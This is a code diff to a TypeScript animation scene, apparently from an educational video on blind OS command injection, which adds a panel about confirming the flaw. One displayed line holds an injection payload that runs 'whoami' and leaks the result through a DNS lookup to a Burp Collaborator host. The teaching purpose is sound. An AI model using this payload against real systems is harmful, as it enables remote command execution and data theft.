@@ -64,6 +64,7 @@ export default makeScene2D(function* (view) {
   const stamp = createRef<Node>();
   const snippetPanel = createRef<Node>();
   const panelB = createRef<Node>();
+  const panelC = createRef<Node>();
 
   stage().add(
     <Node ref={world} opacity={0}>
@@ -92,6 +93,17 @@ export default makeScene2D(function* (view) {
           lines={[
             { t: "email=x||nslookup $(whoami).collab.oastify.com||", c: C.mintSoft },
             { t: "Collaborator logs peter-8x4q: blind execution proven", c: C.muted },
+          ]}
+        />
+      </Node>
+      <Node ref={panelC} x={0} y={-214} opacity={0}>
+        <Snippet
+          w={940}
+          h={88}
+          accent={C.provider}
+          lines={[
+            { t: "poll Collaborator -> DNS query from the target", c: C.mintSoft },
+            { t: "prove with paired deltas: 1 s vs 10 s, never one spike", c: C.muted },
           ]}
         />
       </Node>
@@ -148,6 +160,8 @@ export default makeScene2D(function* (view) {
       yield* dance().flaw(2, 0.45);
       yield* p.at(0.42);
       yield* panelB().opacity(1, 0.42, easeOutCubic);
+      yield* p.at(0.7);
+      yield* panelC().opacity(1, 0.42, easeOutCubic);
       yield* p.at(0.5);
       yield* say("each handoff is a trust boundary: check it or lose the account");
       yield* p.at(0.78);
